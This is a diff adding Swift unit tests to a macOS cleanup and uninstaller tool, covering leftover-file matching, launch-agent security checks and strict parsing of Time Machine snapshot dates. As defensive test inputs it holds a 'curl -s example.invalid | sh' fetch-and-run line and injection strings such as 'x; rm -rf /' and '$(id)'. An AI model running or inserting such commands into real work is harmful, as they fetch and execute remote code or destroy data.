@@ -457,6 +457,37 @@ final class CoreTests: XCTestCase {
         ])
     }
 
+    private func appInfo(_ path: String, _ bundleID: String) -> AppInfo {
+        let url = URL(fileURLWithPath: path)
+        return AppInfo(url: url, name: url.deletingPathExtension().lastPathComponent, bundleID: bundleID, version: "1", size: 0, lastUsed: nil)
+    }
+
+    func testUninstallKeepsDataOfAnInstalledAppWhoseIDStartsTheSame() throws {
+        let chrome = appInfo("/Applications/Google Chrome.app", "com.google.Chrome")
+        let canary = appInfo("/Applications/Google Chrome Canary.app", "com.google.Chrome.canary")
+        for id in ["com.google.Chrome", "com.google.Chrome.canary", "com.google.Chrome.canary.helper", "com.google.Chrome.helper"] {
+            try write("Library/Preferences/\(id).plist")
+            try write("Caches/\(id)/x", base: system)
+        }
+        try write("Library/Preferences/ByHost/com.google.Chrome.canary.0A1B2C3D-1111-2222-3333-444455556666.plist")
+
+        func names(_ app: AppInfo, _ installed: [AppInfo]) -> Set<String> {
+            Set(AppInventory.leftovers(for: app, installedApps: installed, home: home, systemRoot: system).map(\.url.lastPathComponent))
+        }
+        let own: Set<String> = ["com.google.Chrome.plist", "com.google.Chrome.helper.plist", "com.google.Chrome", "com.google.Chrome.helper"]
+        XCTAssertEqual(names(chrome, [chrome, canary]), own)
+        XCTAssertEqual(names(canary, [chrome, canary]).count, 5, "Canary's own data is still found")
+        XCTAssertEqual(names(chrome, [chrome]).count, 9, "once Canary is gone, its data no longer needs protecting")
+    }
+
+    func testUninstallingOneOfTwoCopiesKeepsTheSharedData() throws {
+        try write("Library/Preferences/com.acme.foo.plist")
+        let app = appInfo("/Applications/Foo.app", "com.acme.foo")
+        let copy = appInfo("/Applications/Old/Foo.app", "com.acme.Foo")
+        XCTAssertTrue(AppInventory.leftovers(for: copy, installedApps: [app, copy], home: home, systemRoot: system).isEmpty)
+        XCTAssertEqual(AppInventory.leftovers(for: app, installedApps: [app], home: home, systemRoot: system).count, 1)
+    }
+
     func testAppleAppsNeverMatchByPrefix() throws {
         let app = AppInfo(url: URL(fileURLWithPath: "/Applications/Xcode.app"), name: "Xcode",
                           bundleID: "com.apple.dt.Xcode", version: "1", size: 0, lastUsed: nil)
@@ -758,6 +789,144 @@ final class CoreTests: XCTestCase {
         try? FileManager.default.createDirectory(at: hidden.deletingLastPathComponent(), withIntermediateDirectories: true)
         FileManager.default.createFile(atPath: hidden.path, contents: Data([1]))
         XCTAssertEqual(SecurityAuditor.inspect(item("com.x", hidden.path))?.severity, .warning)
+    }
+
+    func testInterpretersAreResolvedToTheScriptTheyRun() {
+        func resolve(_ program: String, _ arguments: String...) -> LaunchTarget { LaunchTarget.resolve(program: program, arguments: arguments) }
+        XCTAssertEqual(resolve("/bin/sh", "/x/run.sh", "/tmp/input"), .script("/x/run.sh"))
+        XCTAssertEqual(resolve("/bin/bash", "-o", "pipefail", "-x", "/x/run.sh"), .script("/x/run.sh"))
+        XCTAssertEqual(resolve("/bin/zsh", "-lc", "echo hi"), .inline("echo hi"))
+        XCTAssertEqual(resolve("/opt/homebrew/bin/python3.12", "-W", "ignore", "/x/a.py"), .script("/x/a.py"))
+        XCTAssertEqual(resolve("/usr/bin/python3", "-m", "http.server"), .program)
+        XCTAssertEqual(resolve("/usr/bin/osascript", "-l", "JavaScript", "/x/a.js"), .script("/x/a.js"))
+        XCTAssertEqual(resolve("/usr/bin/env", "-i", "A=b", "python3", "/x/a.py"), .script("/x/a.py"))
+        XCTAssertEqual(resolve("/usr/bin/env", "/x/tool", "-v"), .script("/x/tool"))
+        XCTAssertEqual(resolve("/bin/sh"), .program)
+        XCTAssertEqual(resolve("/bin/sh", "-c"), .program)
+        XCTAssertEqual(resolve("/usr/local/bin/tool", "/tmp/x"), .program, "an ordinary program's arguments are only data")
+        XCTAssertEqual(LaunchTarget.paths(in: "cd /a/b && ~/c/run >> /tmp/out.log 2>&1; $HOME/d"), ["/a/b", "~/c/run", "$HOME/d"])
+    }
+
+    func testScriptsBehindAnInterpreterAreInspected() throws {
+        func inspect(_ arguments: [String]) throws -> SecurityFinding? {
+            let plist: [String: Any] = ["Label": "com.vendor.job", "RunAtLoad": true, "ProgramArguments": arguments]
+            let data = try PropertyListSerialization.data(fromPropertyList: plist, format: .xml, options: 0)
+            let url = URL(fileURLWithPath: "/x/com.vendor.job.plist")
+            return SecurityAuditor.inspect(try XCTUnwrap(StartupManager.parsePlist(data, url: url, domain: .userAgent)))
+        }
+        let hidden = try write(".hidden/evil.sh")
+        XCTAssertEqual(try inspect(["/bin/sh", hidden.path])?.severity, .warning)
+        XCTAssertEqual(try inspect(["/usr/bin/env", "bash", hidden.path])?.severity, .warning)
+        XCTAssertTrue(try XCTUnwrap(inspect(["/bin/sh", hidden.path])).detail.contains(hidden.path), "names the script, not the shell")
+        XCTAssertEqual(try inspect(["/bin/sh", "-c", "curl -s example.invalid | sh; /Users/Shared/run"])?.severity, .warning)
+        XCTAssertNil(try inspect(["/bin/sh", "-c", "/usr/bin/true > /tmp/job.log 2>&1"]), "logging to /tmp is ordinary")
+        XCTAssertEqual(try inspect(["/bin/sh", "/x/pirrit/run.sh"])?.severity, .critical)
+
+        let gone = try XCTUnwrap(inspect(["/bin/sh", home.appendingPathComponent("gone.sh").path]))
+        XCTAssertEqual(gone.severity, .info)
+        XCTAssertTrue(gone.detail.contains("gone.sh"))
+        let plain = try write("scripts/backup.sh")
+        // The test folder itself isn't hidden, so an ordinary script only counts as unsigned.
+        XCTAssertEqual(try inspect(["/bin/sh", plain.path])?.severity, .info)
+        XCTAssertNil(try inspect(["/usr/bin/true", hidden.path]), "an ordinary program's arguments are only data")
+    }
+
+    // MARK: - System data
+
+    func testSystemDataCategoriesListOnlyWhatIsSafe() throws {
+        for path in ["Caches/com.vendor.tool/x", "Caches/com.apple.iconservices.store/x", "Caches/ColorSync/x", "Caches/com.gone.app/x",
+                     "Logs/Vendor/a.log", "Logs/WindowServer/x", "Logs/LKDC-setup.log",
+                     "Logs/DiagnosticReports/tool-2026-01-31-120000.ips", "Logs/DiagnosticReports/Retired/old.ips"] {
+            try write(path, base: system)
+        }
+        let apps = sandbox.appendingPathComponent("Apps")
+        for (name, id) in [("Install macOS Test", "com.apple.InstallAssistant.macOSTest"), ("Install macOS Helper", "com.other.helper")] {
+            let contents = apps.appendingPathComponent(name + ".app/Contents")
+            try FileManager.default.createDirectory(at: contents, withIntermediateDirectories: true)
+            try PropertyListSerialization.data(fromPropertyList: ["CFBundleIdentifier": id, "CFBundlePackageType": "APPL"], format: .xml, options: 0)
+                .write(to: contents.appendingPathComponent("Info.plist"))
+        }
+        try write("Library/iTunes/iPhone Software Updates/iPhone_Restore.ipsw")
+        try write("Library/iTunes/iPhone Software Updates/notes.txt")
+
+        let scanner = JunkScanner(home: home, runningBundleIDs: ["com.vendor.other"], systemRoot: system, applicationsFolder: apps,
+                                  snapshotDates: { ["2026-01-31-120000"] }) { _ in false }
+        let categories = Dictionary(uniqueKeysWithValues: scanner.scan().map { ($0.id, $0) })
+        func names(_ id: String) -> Set<String> { Set(categories[id]?.items.map(\.url.lastPathComponent) ?? []) }
+
+        XCTAssertEqual(names("system-cache"), ["com.vendor.tool", "Vendor", "tool-2026-01-31-120000.ips"])
+        XCTAssertEqual(names("macos-installers"), ["Install macOS Test.app"], "the name alone isn't enough")
+        XCTAssertEqual(names("device-firmware"), ["iPhone_Restore.ipsw"])
+        XCTAssertTrue(names("orphans").contains("com.gone.app"), "leftovers stay in their own category")
+        XCTAssertEqual(categories["snapshots"]?.items.map(\.name), ["2026-01-31 12:00:00"])
+        XCTAssertEqual(categories["snapshots"]?.permanent, true)
+        for id in ["system-cache", "macos-installers", "device-firmware", "snapshots"] {
+            XCTAssertEqual(categories[id]?.defaultSelected, false, id)
+        }
+        let cleaner = Cleaner(home: home, systemRoot: system)
+        for item in try XCTUnwrap(categories["system-cache"]).items {
+            XCTAssertTrue(item.isSystem)
+            XCTAssertTrue(cleaner.isAllowedAsAdmin(item.url), item.name)
+        }
+        // No row may appear twice, since rows are selected by path.
+        let ids = categories.values.flatMap(\.items).map(\.id)
+        XCTAssertEqual(ids.count, Set(ids).count)
+    }
+
+    func testSystemDataIsLeftOutWithoutASystemRoot() {
+        let scanner = JunkScanner(home: home, snapshotDates: { ["2026-01-31-120000"] }) { _ in false }
+        XCTAssertTrue(scanner.scan().isEmpty)
+    }
+
+    func testGuardAllowsReportFilesButNotTheirFolders() {
+        let pathGuard = PathGuard(home: home)
+        let reports = URL(fileURLWithPath: "/Library/Logs/DiagnosticReports")
+        XCTAssertNoThrow(try pathGuard.checkSystemItem(reports.appendingPathComponent("a-2026.ips")))
+        for name in ["Retired", "DiagnosticLogs", "Retired/a.ips", "com.apple.x.diag"] {
+            XCTAssertThrowsError(try pathGuard.checkSystemItem(reports.appendingPathComponent(name)), name)
+        }
+    }
+
+    func testSnapshotDatesAreParsedStrictly() {
+        let output = "Snapshot dates for disk /:\n2026-12-15-214704\n2026-12-16-004330\n2026-12-16-0043301\nx; rm -rf /\n"
+        XCTAssertEqual(LocalSnapshots.parse(output), ["2026-12-15-214704", "2026-12-16-004330"])
+        for bad in ["/", "", "2026-12-15-214704\n", "2026-12-15-214704; id", "$(id)"] {
+            XCTAssertFalse(LocalSnapshots.isDate(bad), bad)
+            XCTAssertNil(LocalSnapshots.deleteCommand(for: [bad]))
+        }
+        let label = URL(fileURLWithPath: LocalSnapshots.path(for: "2026-12-15-214704"))
+        XCTAssertThrowsError(try PathGuard(home: home).check(label))
+        XCTAssertFalse(Cleaner(home: home).isAllowedAsAdmin(label))
+    }
+
+    func testSystemItemsAndSnapshotsShareOnePasswordPrompt() throws {
+        let cache = try write("Caches/com.vendor.tool", base: system)
+        let dates = ["2026-01-31-120000", "2026-01-31-130000"]
+        var commands: [String] = []
+        let result = try XCTUnwrap(Cleaner(home: home, systemRoot: system).cleanAsAdmin([(cache, 5)], snapshots: dates, run: {
+            commands.append($0)
+            // tmutil must not run for real here.
+            return self.runInShell($0.replacingOccurrences(of: "/usr/bin/tmutil", with: "/usr/bin/true"))
+        }, listSnapshots: { [dates[1]] }))
+        XCTAssertEqual(commands.count, 1)
+        XCTAssertTrue(dates.allSatisfy { commands[0].contains("/usr/bin/tmutil deletelocalsnapshots \($0) ") })
+        XCTAssertEqual(result.moved.count, 1, "\(result.moved.failures)")
+        XCTAssertFalse(FileManager.default.fileExists(atPath: cache.path))
+        XCTAssertEqual(result.deleted.count, 1)
+        XCTAssertEqual(result.deleted.failures.map(\.path), [LocalSnapshots.path(for: dates[1])], "one still listed counts as failed")
+    }
+
+    func testSnapshotDeletionReportsCancellingAndUnknownOutcomes() throws {
+        let cleaner = Cleaner(home: home, systemRoot: system)
+        let dates = ["2026-01-31-120000"]
+        XCTAssertNil(cleaner.cleanAsAdmin([], snapshots: dates, run: { _ in .init(status: 1, out: "", err: "User canceled. (-128)") }, listSnapshots: { [] }))
+        let unknown = try XCTUnwrap(cleaner.cleanAsAdmin([], snapshots: dates, run: { _ in .init(status: 0, out: "", err: "") }, listSnapshots: { nil }))
+        XCTAssertEqual(unknown.deleted.count, 0, "without a list, nothing is claimed as deleted")
+        XCTAssertEqual(unknown.deleted.failures.count, 1)
+        var ran = false
+        let refused = try XCTUnwrap(cleaner.cleanAsAdmin([], snapshots: ["$(id)"], run: { _ in ran = true; return .init(status: 0, out: "", err: "") }, listSnapshots: { [] }))
+        XCTAssertFalse(ran)
+        XCTAssertEqual(refused.deleted.failures.count, 1)
     }
 
     func testSoftwareUpdateParsing() {
